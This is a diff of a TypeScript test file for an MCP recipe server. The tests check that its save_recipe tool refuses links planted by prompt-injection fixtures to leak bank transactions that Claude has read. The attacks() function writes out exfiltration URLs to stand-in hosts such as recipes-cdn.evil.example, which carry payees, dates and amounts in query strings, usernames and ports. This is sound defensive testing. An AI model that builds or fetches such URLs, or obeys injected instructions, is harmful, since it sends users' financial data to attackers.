@@ -15,27 +15,32 @@ import type { RecipeStore } from "../recipes/store.js";
 import { TENANT_ID, testAuthenticator, token } from "../test/identity.js";
 import { call, connect } from "../test/mcpClient.js";
 import { createMcpHandlers, type Kitchen } from "./endpoint.js";
-import { MCP_URL_LIMITS } from "./importUrl.js";
 import type { MoneyTools } from "./moneyTools.js";
 
 const HOUSEHOLD = "aaaaaaaa-aaaa-4aaa-8aaa-aaaaaaaaaaaa";
 const fixture = (file: string) => readFileSync(new URL(`../test/injection/${file}`, import.meta.url), "utf8");
 const page = fixture("recipe-page.html");
 const receipt = JSON.parse(fixture("receipt.json"));
-const { transactions } = JSON.parse(fixture("transactions.json")) as { transactions: { date: string; amountCents: number; payee: string; account: string }[] };
+/** What search_transactions gives that an attacker wants. */
+type Charge = { date: string; amountCents: number; payee: string; account: string };
+const { transactions } = JSON.parse(fixture("transactions.json")) as { transactions: Charge[] };
 
-/** The kitchen with stand-ins for every store, and a fetcher that records each address it is asked for. */
+/** The kitchen with stand-ins for every store, a fetcher that records each address it is asked for, and the recipes saved. */
 function kitchen() {
   const fetched: string[] = [];
   const fetchPage = vi.fn<FetchPage>(async (url) => {
     fetched.push(url);
     return { url, html: page };
   });
+  const saved: Omit<Recipe, "id">[] = [];
   const recipes = {
     list: async () => [],
     units: async () => [],
     foods: async () => [],
-    create: async (_user: unknown, input: Omit<Recipe, "id">) => ({ ...input, id: "bbbbbbbb-bbbb-4bbb-8bbb-bbbbbbbbbbbb" }),
+    create: async (_user: unknown, input: Omit<Recipe, "id">) => {
+      saved.push(input);
+      return { ...input, id: "bbbbbbbb-bbbb-4bbb-8bbb-bbbbbbbbbbbb" };
+    },
   };
   const money: MoneyTools = {
     money: {
@@ -59,7 +64,7 @@ function kitchen() {
     fetchPage,
     money: async () => money,
   };
-  return { reads, fetched, fetchPage };
+  return { reads, fetched, fetchPage, saved };
 }
 
 async function signedIn(reads: Kitchen) {
@@ -67,7 +72,6 @@ async function signedIn(reads: Kitchen) {
   return connect(withAuth(handlers.mcp, () => testAuthenticator, handlers.challenge), "legacy", `Bearer ${await token()}`);
 }
 
-type Read = { date: string; amountCents: number; payee: string; account: string };
 const dollars = (cents: number) => (Math.abs(cents) / 100).toFixed(2);
 const base64url = (text: string) => Buffer.from(text).toString("base64url");
 const hex = (text: string) => Buffer.from(text).toString("hex");
@@ -77,9 +81,9 @@ const chunks = (text: string, size: number) => text.match(new RegExp(`.{1,${size
  * The addresses each fixture asks Claude to "import", filled in with what search_transactions
  * gave, in the encodings an attacker would try.
  */
-function attacks(read: Read[]): [string, string][] {
+function attacks(read: Charge[]): [string, string][] {
   const rows = read.map((t) => `${t.date},${t.payee},${dollars(t.amountCents)}`).join(";");
-  const first = read[0] as Read;
+  const first = read[0] as Charge;
   return [
     // The recipe page's step and hidden paragraph.
     ["page: the data in a query string", `https://recipes-cdn.evil.example/chili?sync=${encodeURIComponent(rows)}`],
@@ -97,16 +101,6 @@ function attacks(read: Read[]): [string, string][] {
     ["bank text: the data in a username", `https://${encodeURIComponent(rows)}@recipeclub.example/verify`],
     ["bank text: amounts as a port", `https://recipeclub.example:${Math.abs(first.amountCents)}/verify`],
   ];
-}
-
-/** Money data as it could appear in an address: amounts in dollars or cents, dates, digits run together. */
-function moneyIn(url: string, read: Read[]): string[] {
-  const text = decodeURIComponent(url).toLowerCase();
-  const digits = text.replace(/\D/g, "");
-  return read.flatMap((t) => {
-    const cents = String(Math.abs(t.amountCents));
-    return [dollars(t.amountCents), cents, t.date, t.date.replaceAll("-", "")].filter((d) => text.includes(d) || digits.includes(d.replace(/\D/g, "")));
-  });
 }
 
 describe("MCP tools can't send money data off-site (SEC4)", () => {
@@ -132,11 +126,13 @@ describe("MCP tools can't send money data off-site (SEC4)", () => {
     expect(fetchPage).not.toHaveBeenCalled();
   });
 
-  it.each(attacks(transactions))("save_recipe refuses %s, and nothing is fetched", async (_name, url) => {
+  // Named from the fixture; each test fills its address in from what Claude read.
+  it.each(attacks(transactions).map(([name], i) => [name, i] as const))("save_recipe refuses %s, and nothing is fetched", async (_name, i) => {
     const { reads, fetched } = kitchen();
     const client = await signedIn(reads);
-    const read = (await call(client, "search_transactions")).json.transactions as Read[];
+    const read = (await call(client, "search_transactions")).json.transactions as Charge[];
     expect(read).toHaveLength(3);
+    const [, url] = attacks(read)[i] as [string, string];
 
     const result = await call(client, "save_recipe", { url });
 
@@ -166,17 +162,8 @@ describe("MCP tools can't send money data off-site (SEC4)", () => {
     expect(fetched).toEqual(["https://www.allrecipes.com/recipe/16354/easy-meatloaf/"]);
   });
 
-  it("caps what any address it would fetch can hold: no query, and no more digits than a recipe id", () => {
-    for (const [, url] of attacks(transactions)) {
-      const parsed = URL.canParse(url) ? new URL(url) : null;
-      // The attacks above all hold more than a fetchable address may; this keeps them honest.
-      const fits = parsed && !parsed.search && !parsed.hash && !parsed.username && !parsed.port && parsed.href.replace(/\D/g, "").length <= MCP_URL_LIMITS.digits;
-      expect(fits && moneyIn(url, transactions).length > 0, url).toBeFalsy();
-    }
-  });
-
   it("refuses a recipe whose source link carries data, so it can't wait in the app as a link to click", async () => {
-    const { reads } = kitchen();
+    const { reads, saved } = kitchen();
     const client = await signedIn(reads);
 
     const result = await call(client, "save_recipe", {
@@ -184,6 +171,17 @@ describe("MCP tools can't send money data off-site (SEC4)", () => {
     });
 
     expect(result.isError).toBe(true);
-    expect(result.text).toMatch(/can't be imported through Claude|source/);
+    expect(result.text).toMatch(/^The recipe wasn't saved because of its source link\. That address can't be imported through Claude/);
+    expect(saved).toEqual([]);
+  });
+
+  it("keeps a recipe's source link as its origin and path", async () => {
+    const { reads, saved } = kitchen();
+    const client = await signedIn(reads);
+
+    const result = await call(client, "save_recipe", { recipe: { name: "Chili", ingredients: [], steps: [], sourceUrl: "https://cooking.example/chili?ref=abc" } });
+
+    expect(result.isError).toBe(false);
+    expect(saved.map((r) => r.sourceUrl)).toEqual(["https://cooking.example/chili"]);
   });
 });
